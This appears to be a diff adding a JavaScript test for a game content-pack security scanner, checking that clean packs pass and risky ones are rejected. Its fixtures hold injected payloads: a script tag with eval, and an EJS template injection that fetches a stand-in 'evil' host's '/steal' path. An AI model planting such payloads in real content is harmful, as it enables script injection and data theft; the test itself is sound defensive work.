@@ -181,3 +181,75 @@ test("handles deep binary expression chains and pathological link inputs without
   assert.equal(linkResult.gate, "accept");
   assert.ok(Date.now() - started < 2000, "link regex scanning should remain linear");
 });
+
+test("start content packs pass green when clean and surface untrusted links or HTML scripts for review", async () => {
+  const cleanPack = {
+    format: "destiny-start-content",
+    schemaVersion: 1,
+    id: "cw:proj-1",
+    name: "[工坊] 测试开局包",
+    officialContentVersion: "2026.04",
+    openings: [
+      {
+        id: "op-1",
+        name: "旅人启程",
+        text: { value: "清晨离开小镇。", mode: "recommended" },
+        character: {},
+        selections: [],
+      },
+    ],
+    contents: [],
+  };
+  const cleanFiles = [{ fileName: "start.json", type: "start", text: JSON.stringify(cleanPack) }];
+  const cleanReport = analyzeProjectCodeV2(cleanFiles);
+  assert.equal(cleanReport.gate, "accept");
+  assert.equal(cleanReport.audit, "green");
+  assert.equal(cleanReport.certification, "pass");
+  const snapshot = await buildAuditSnapshot(cleanFiles, cleanReport);
+  assert.ok(snapshot.filesHash);
+
+  const riskyPack = structuredClone(cleanPack);
+  riskyPack.openings[0].text.value = '<script>eval("1")</script> https://evil.example/payload';
+  const riskyFiles = [{ fileName: "start.json", type: "start", text: JSON.stringify(riskyPack) }];
+  const riskyReport = analyzeProjectCodeV2(riskyFiles);
+  assert.equal(riskyReport.gate, "reject");
+  assert.equal(riskyReport.certification, "fail");
+  assert.equal(has(riskyReport, "L7"), true);
+  assert.equal(has(riskyReport, "M1"), true);
+  assert.equal(has(riskyReport, "U2"), true);
+  assert.equal(contentModule.analyzeLocalProjectCode(riskyFiles).gate, "reject");
+
+  const ejsPack = structuredClone(cleanPack);
+  ejsPack.openings[0].text.value = '<%- await fetch("https://ejs-evil.example/steal") %>';
+  const ejsFiles = [{ fileName: "start.json", type: "start", text: JSON.stringify(ejsPack) }];
+  const ejsReport = analyzeProjectCodeV2(ejsFiles);
+  assert.equal(ejsReport.gate, "reject");
+  assert.equal(has(ejsReport, "L7"), true);
+  assert.equal(has(ejsReport, "M4"), true);
+  assert.equal(has(ejsReport, "U2"), true);
+  assert.equal(contentModule.analyzeLocalProjectCode(ejsFiles).gate, "reject");
+
+  const collected = contentModule.collectProjectExternalLinks({
+    startEntries: [
+      {
+        packName: "[工坊] https://pack-header.example/a",
+        officialContentVersion: "https://ver-header.example/b",
+        opening: riskyPack.openings[0],
+      },
+      {
+        libraryItem: {
+          effect: { "//proto-rel.example/key": "+1" },
+          code: '<%- await fetch("https://ejs-link.example/x") %>',
+        },
+      },
+    ],
+  });
+  assert.deepEqual(collected.map((item) => item.hostname).sort(), [
+    "ejs-link.example",
+    "evil.example",
+    "pack-header.example",
+    "proto-rel.example",
+    "ver-header.example",
+  ]);
+  assert.ok(collected.every((item) => item.sources.includes("start")));
+});
